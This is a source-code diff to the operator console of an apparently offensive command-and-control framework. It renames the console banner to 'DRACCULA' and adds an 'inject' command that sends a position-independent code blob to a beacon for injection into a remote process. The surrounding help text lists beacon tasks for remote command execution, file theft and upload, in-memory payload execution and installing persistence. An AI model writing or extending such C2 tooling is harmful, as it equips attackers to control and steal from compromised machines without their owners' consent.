@@ -74,7 +74,7 @@ fn print_banner(user: str, server: str, pretty: bool) needs { std.sys.Stdio } fa
     if !pretty { return }
     let w = 52u64
     let bar = "────────────────────────────────────────────────────"
-    let l1 = pad_right("  SLOP C2  ·  operator console", w)
+    let l1 = pad_right("  DRACCULA  ·  operator console", w)
     let l2 = pad_right("  operator: $user    server: $server", w)
     std.sys.Stdio.write_out("\n  \x1b[91m╭$bar╮\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91m│\x1b[0m\x1b[1m$l1\x1b[0m\x1b[91m│\x1b[0m\n")?
@@ -85,7 +85,7 @@ fn print_banner(user: str, server: str, pretty: bool) needs { std.sys.Stdio } fa
 
 fn print_help(pretty: bool) needs { std.sys.Stdio } fails { std.sys.IoError } {
     if !pretty {
-        std.sys.Stdio.write_out("commands:\n  beacons | list\n  events\n  tasks <beacon_id>\n  exec <beacon_id> <command...>\n  ls <beacon_id> [path]\n  cat <beacon_id> <path>\n  download <beacon_id> <remote> [local]\n  upload <beacon_id> <local> <remote>\n  pic <beacon_id> <local_blob>\n  sysinfo|ps|netstat|env <beacon_id>\n  sleep <beacon_id> <ms> <jitter%>\n  persist <beacon_id>\n  exit-beacon <beacon_id>\n  result <task_id> | wait <task_id>\n  raw <protocol line>\n  quit\n")?
+        std.sys.Stdio.write_out("commands:\n  beacons | list\n  events\n  tasks <beacon_id>\n  exec <beacon_id> <command...>\n  ls <beacon_id> [path]\n  cat <beacon_id> <path>\n  download <beacon_id> <remote> [local]\n  upload <beacon_id> <local> <remote>\n  pic <beacon_id> <local_blob>\n  inject <beacon_id> <pid> <local_blob>\n  sysinfo|ps|netstat|env <beacon_id>\n  sleep <beacon_id> <ms> <jitter%>\n  persist <beacon_id>\n  exit-beacon <beacon_id>\n  result <task_id> | wait <task_id>\n  raw <protocol line>\n  quit\n")?
         return
     }
     std.sys.Stdio.write_out("  \x1b[1mCOMMANDS\x1b[0m\n")?
@@ -98,6 +98,7 @@ fn print_help(pretty: bool) needs { std.sys.Stdio } fails { std.sys.IoError } {
     std.sys.Stdio.write_out("  \x1b[91mdownload\x1b[0m \x1b[2m<beacon> <remote> [local]\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91mupload\x1b[0m \x1b[2m<beacon> <local> <remote>\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91mpic\x1b[0m \x1b[2m<beacon> <local_blob>\x1b[0m   \x1b[2mrun raw PIC blob in memory\x1b[0m\n")?
+    std.sys.Stdio.write_out("  \x1b[91minject\x1b[0m \x1b[2m<beacon> <pid> <blob>\x1b[0m \x1b[2minject PIC blob into a remote process\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91msysinfo\x1b[0m \x1b[2m| \x1b[0m\x1b[91mps\x1b[0m \x1b[2m| \x1b[0m\x1b[91mnetstat\x1b[0m \x1b[2m| \x1b[0m\x1b[91menv\x1b[0m \x1b[2m<beacon>\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91msleep\x1b[0m \x1b[2m<beacon> <ms> <jitter%>\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91mpersist\x1b[0m \x1b[2m<beacon>\x1b[0m            \x1b[2minstall persistence\x1b[0m\n")?
@@ -479,6 +480,11 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
         let bid = parse_u64_or(parts[1], 0u64)
         let data = std.sys.Fs.read(parts[2])?
         do_task(raw, mut poll, mut buf, bid, "pic", data.view_of(), [], true, pretty)?
+    } else if cmd == "inject" && parts.len() >= 4 {
+        let bid = parse_u64_or(parts[1], 0u64)
+        let pid = parts[2].clone()
+        let data = std.sys.Fs.read(parts[3])?
+        do_task(raw, mut poll, mut buf, bid, "inject", std.bytes.of_str(pid), data, true, pretty)?
     } else {
         if pretty {
             std.sys.Stdio.write_out("  \x1b[31m✖ unknown command\x1b[0m \x1b[1m$cmd\x1b[0m \x1b[2m(try help)\x1b[0m\n")?
